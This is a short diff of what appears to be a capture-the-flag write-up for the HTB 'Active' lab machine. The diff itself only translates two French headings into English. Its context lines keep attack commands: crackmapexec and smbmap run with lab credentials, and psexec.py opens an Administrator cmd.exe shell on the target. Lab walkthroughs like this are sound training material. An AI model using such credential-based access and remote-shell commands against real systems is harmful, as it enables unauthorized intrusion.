@@ -189,7 +189,7 @@ crackmapexec smb 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18' --sha
 
 <figure><img src="../../../.gitbook/assets/image (1654).png" alt=""><figcaption></figcaption></figure>
 
-### Obtention du Flag 'user.txt':
+### user.txt Flag Obtained:
 
 ```bash
 smbmap -H 10.10.10.100 -u 'SVC_TGS' -p 'GPPstillStandingStrong2k18' -r Users
@@ -281,7 +281,7 @@ psexec.py active.htb/Administrator:Ticketmaster1968@10.10.10.100 cmd.exe
 
 <figure><img src="../../../.gitbook/assets/image (2104).png" alt=""><figcaption></figcaption></figure>
 
-### **Obtention de la Flag Finale:**
+### **Final Flag Obtained:**
 
 Successfully getting the final flag once the administrator access is acquired.
 
